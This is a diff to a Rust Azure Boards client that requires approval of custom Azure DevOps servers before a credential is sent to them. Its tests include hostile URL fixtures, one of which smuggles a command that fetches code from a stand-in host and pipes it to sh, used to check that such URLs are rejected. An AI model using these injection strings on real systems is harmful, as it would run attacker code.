@@ -1,5 +1,8 @@
 //! Azure Boards work items through the Azure DevOps REST API.
 
+/// The Azure DevOps Server collections a user approved to receive their Azure credential.
+pub mod servers;
+
 use std::{
     fmt, io,
     process::{Command, Stdio},
@@ -9,6 +12,7 @@ use std::{
 
 use base64::{Engine, engine::general_purpose::STANDARD};
 use chrono::{DateTime, SecondsFormat, Utc};
+use easy_ext::ext;
 use serde::Deserialize;
 use serde_json::{Value, json};
 use thiserror::Error;
@@ -20,6 +24,7 @@ use ureq::{
 };
 use url::{Host, Url};
 
+use self::servers::Server;
 use crate::{
     child::ChildExt,
     domain::{
@@ -110,7 +115,7 @@ impl fmt::Debug for Credential {
 }
 
 /// The settings do not describe a destination.
-#[derive(Debug, Error, PartialEq, Eq)]
+#[derive(Debug, Error)]
 pub enum SettingsError {
     /// A required setting is empty.
     #[error("the Azure DevOps {0} must not be empty")]
@@ -132,11 +137,17 @@ pub enum SettingsError {
     /// The URL would send the credential unencrypted.
     #[error("the Azure DevOps URL must use https (http is accepted only for localhost)")]
     Insecure,
-    /// A custom URL was selected without the operator authorizing the same collection.
+    /// The project selects a server the user has not approved to receive their credential.
     #[error(
-        "custom Azure DevOps URL is not authorized; set TJ_AZURE_DEVOPS_ORGANIZATION_URL to the exact trusted organization or collection URL"
+        "{0} is not an approved Azure DevOps server; if you trust it with your Azure credential, run `tj item allow \"{0}\"` once"
     )]
-    Untrusted,
+    Unapproved(Server),
+    /// The project selects a server no approval may name.
+    #[error("the project's Azure DevOps server cannot be approved")]
+    Unapprovable(#[source] servers::ParseError),
+    /// The approved servers could not be read.
+    #[error(transparent)]
+    Approvals(servers::ReadError),
 }
 
 /// Azure Boards work items in one project, created as one work item type.
@@ -162,11 +173,12 @@ impl fmt::Debug for Boards {
 }
 
 impl Boards {
-    /// Prepare the client. Only the operator may supply the trusted custom organization URL.
+    /// Prepare the client. A server other than Azure DevOps Services must be `approved`, which is
+    /// read only then.
     pub fn new(
         settings: Settings,
         credential: Credential,
-        trusted_organization_url: Option<&str>,
+        approved: impl FnOnce() -> Result<Vec<Server>, servers::ReadError>,
     ) -> Result<Self, SettingsError> {
         let Settings {
             organization,
@@ -194,7 +206,7 @@ impl Boards {
             })
         };
         let cloud = select(&format!("dev.azure.com/{organization}"))?;
-        let collection = organization_url(url.as_deref(), &organization, trusted_organization_url)?;
+        let collection = organization_url(url.as_deref(), &organization, approved)?;
         let selection = if collection.is_cloud(&organization) {
             cloud
         } else {
@@ -667,34 +679,44 @@ fn literal(text: &str) -> String {
     text.replace('\'', "''")
 }
 
-/// The organization's base URL, validated.
+/// The organization's base URL, validated. A server other than Azure DevOps Services must be
+/// `approved`, which is read only then.
 fn organization_url(
     url: Option<&str>,
     organization: &str,
-    trusted: Option<&str>,
+    approved: impl FnOnce() -> Result<Vec<Server>, servers::ReadError>,
 ) -> Result<Collection, SettingsError> {
     let cloud_url = format!("https://dev.azure.com/{organization}");
     let collection = Collection::parse(url.unwrap_or(&cloud_url)).ok_or(SettingsError::Url)?;
     let base = collection.url();
-    if base.scheme() == "http" && !is_loopback(base) {
+    if base.scheme() == "http" && !base.is_loopback() {
         return Err(SettingsError::Insecure);
     }
-    if !collection.is_cloud(organization)
-        && !trusted
-            .and_then(Collection::parse)
-            .is_some_and(|approved| approved == collection)
-    {
-        return Err(SettingsError::Untrusted);
+    if collection.is_cloud(organization) {
+        return Ok(collection);
     }
-    Ok(collection)
+    let server = Server::new(collection).map_err(SettingsError::Unapprovable)?;
+    if approved()
+        .map_err(SettingsError::Approvals)?
+        .contains(&server)
+    {
+        Ok(server.into_collection())
+    } else {
+        Err(SettingsError::Unapproved(server))
+    }
 }
 
-fn is_loopback(url: &Url) -> bool {
-    match url.host() {
-        Some(Host::Domain(name)) => name.eq_ignore_ascii_case("localhost"),
-        Some(Host::Ipv4(address)) => address.is_loopback(),
-        Some(Host::Ipv6(address)) => address.is_loopback(),
-        None => false,
+/// Where a URL points.
+#[ext(UrlExt)]
+impl Url {
+    /// Whether the host is this machine, where http cannot expose a credential.
+    fn is_loopback(&self) -> bool {
+        match self.host() {
+            Some(Host::Domain(name)) => name.eq_ignore_ascii_case("localhost"),
+            Some(Host::Ipv4(address)) => address.is_loopback(),
+            Some(Host::Ipv6(address)) => address.is_loopback(),
+            None => false,
+        }
     }
 }
 
@@ -1003,7 +1025,10 @@ mod tests {
     }
 
     fn boards() -> Boards {
-        Boards::new(settings(), Credential::Pat("secret".to_owned()), None).unwrap()
+        Boards::new(settings(), Credential::Pat("secret".to_owned()), || {
+            Ok(Vec::new())
+        })
+        .unwrap()
     }
 
     fn draft(title: &str, fields: &[(&str, &str)], parent: Option<&str>) -> Draft {
@@ -1086,7 +1111,7 @@ mod tests {
                 ..settings()
             },
             Credential::Pat("secret".to_owned()),
-            None,
+            || Ok(Vec::new()),
         )
         .unwrap();
         assert!(
@@ -1158,22 +1183,29 @@ mod tests {
     #[test]
     fn urls_default_to_the_organization_and_must_be_secure() {
         assert_eq!(boards().base.as_str(), "https://dev.azure.com/Contoso");
-        let with = |url: &str, trusted: Option<&str>| {
+        let with = |url: &str, approved: &[&str]| {
+            let servers: Vec<_> = approved
+                .iter()
+                .map(|server| Server::parse(server).unwrap())
+                .collect();
             Boards::new(
                 Settings {
                     url: Some(url.to_owned()),
                     ..settings()
                 },
                 Credential::Pat("fixture-only".to_owned()),
-                trusted,
+                || Ok(servers),
             )
             .map(|board| board.destination.tracker().scope().as_str().to_owned())
+        };
+        let unapproved = |result: Result<String, SettingsError>| {
+            matches!(result, Err(SettingsError::Unapproved(_)))
         };
         for cloud in [
             "https://dev.azure.com/contoso/",
             "https://Contoso.visualstudio.com/",
         ] {
-            assert_eq!(with(cloud, None).unwrap(), "dev.azure.com/contoso");
+            assert_eq!(with(cloud, &[]).unwrap(), "dev.azure.com/contoso");
         }
         for custom in [
             "https://devops.example.com:8443/tfs/Contoso",
@@ -1182,15 +1214,24 @@ mod tests {
             "http://[::1]:8080/contoso",
             "http://localhost/contoso",
         ] {
-            assert_eq!(with(custom, None), Err(SettingsError::Untrusted));
-            assert_eq!(
-                with(custom, Some("https://dev.azure.com/contoso")),
-                Err(SettingsError::Untrusted)
-            );
-            assert_eq!(with(custom, Some(custom)).unwrap(), custom);
+            assert!(unapproved(with(custom, &[])), "{custom}");
+            assert!(unapproved(with(custom, &["https://dev.azure.com/contoso"])));
+            assert_eq!(with(custom, &[custom]).unwrap(), custom);
         }
-        let trusted = Some("https://devops.example.com/tfs/Contoso/");
-        for unapproved in [
+        // Projects on different servers each work once both are approved.
+        let both = [
+            "https://devops.example.com/tfs/Contoso/",
+            "https://boards.example.org/tfs/Fabrikam",
+        ];
+        assert_eq!(
+            with("https://devops.example.com/tfs/Contoso", &both).unwrap(),
+            "https://devops.example.com/tfs/Contoso"
+        );
+        assert_eq!(
+            with("https://boards.example.org/tfs/Fabrikam/", &both).unwrap(),
+            "https://boards.example.org/tfs/Fabrikam"
+        );
+        for elsewhere in [
             "https://devops.example.com.evil.invalid/tfs/Contoso",
             "https://devops.example.com/tfs/contoso",
             "https://devops.example.com:8443/tfs/Contoso",
@@ -1200,20 +1241,36 @@ mod tests {
             "https://contoso.visualstudio.com:444",
             "http://127.0.0.1/contoso",
         ] {
-            assert_eq!(
-                with(unapproved, trusted),
-                Err(SettingsError::Untrusted),
-                "{unapproved}"
-            );
+            assert!(unapproved(with(elsewhere, &both)), "{elsewhere}");
         }
         assert_eq!(
-            with("https://devops.example.com/tfs/Contoso", trusted).unwrap(),
-            "https://devops.example.com/tfs/Contoso"
+            with("https://devops.example.com/tfs/Contoso", &[])
+                .unwrap_err()
+                .to_string(),
+            "https://devops.example.com/tfs/Contoso is not an approved Azure DevOps server; if you \
+             trust it with your Azure credential, run \
+             `tj item allow \"https://devops.example.com/tfs/Contoso\"` once"
         );
+        // A URL that a shell would read differently is never offered as a command to run.
+        for hostile in [
+            "https://x.example/a;curl$IFS'evil.example/x'|sh",
+            "https://x.example/a&calc",
+            "https://x.example/$(id)",
+            "https://x.example/a%zz",
+        ] {
+            let error = with(hostile, &[]).unwrap_err();
+            assert!(
+                matches!(
+                    error,
+                    SettingsError::Unapprovable(servers::ParseError::Characters(_))
+                ),
+                "{hostile}: {error}"
+            );
+            assert!(!error.to_string().contains("tj item allow"), "{error}");
+        }
         for remote in ["http://dev.azure.com/contoso", "http://10.0.0.1/contoso"] {
-            assert_eq!(
-                with(remote, Some(remote)),
-                Err(SettingsError::Insecure),
+            assert!(
+                matches!(with(remote, &[]), Err(SettingsError::Insecure)),
                 "{remote}"
             );
         }
@@ -1223,8 +1280,28 @@ mod tests {
             "https://user:pass@dev.azure.com/contoso",
             "https://dev.azure.com/contoso?x=1",
         ] {
-            assert_eq!(with(bad, Some(bad)), Err(SettingsError::Url), "{bad}");
+            assert!(matches!(with(bad, &[]), Err(SettingsError::Url)), "{bad}");
         }
+    }
+
+    #[test]
+    fn approved_servers_are_read_only_for_a_server_that_needs_approval() {
+        let unreadable = || {
+            Err(servers::ReadError::Unreadable {
+                file: "azure.toml".into(),
+                source: io::Error::other("truncated"),
+            })
+        };
+        let on = |url: &str| Settings {
+            url: Some(url.to_owned()),
+            ..settings()
+        };
+        let pat = || Credential::Pat("fixture-only".to_owned());
+        assert!(Boards::new(on("https://dev.azure.com/contoso"), pat(), unreadable).is_ok());
+        assert!(matches!(
+            Boards::new(on("https://boards.example/tfs/Contoso"), pat(), unreadable),
+            Err(SettingsError::Approvals(_))
+        ));
     }
 
     #[test]
@@ -1236,7 +1313,7 @@ mod tests {
                     ..settings()
                 },
                 Credential::Pat("fixture-only".to_owned()),
-                Some(url),
+                || Ok(vec![Server::parse(url).unwrap()]),
             )
             .unwrap()
         };
@@ -1256,8 +1333,9 @@ mod tests {
 
     #[test]
     fn settings_must_name_an_organization_project_and_type() {
-        let with =
-            |settings: Settings| Boards::new(settings, Credential::AzureCli, None).map(|_| ());
+        let with = |settings: Settings| {
+            Boards::new(settings, Credential::AzureCli, || Ok(Vec::new())).map(|_| ())
+        };
         for (broken, what) in [
             (
                 Settings {
@@ -1281,7 +1359,10 @@ mod tests {
                 "work item type",
             ),
         ] {
-            assert_eq!(with(broken), Err(SettingsError::Empty(what)));
+            assert!(
+                matches!(with(broken), Err(SettingsError::Empty(name)) if name == what),
+                "{what}"
+            );
         }
         for organization in ["a b", "a/b"] {
             assert!(matches!(
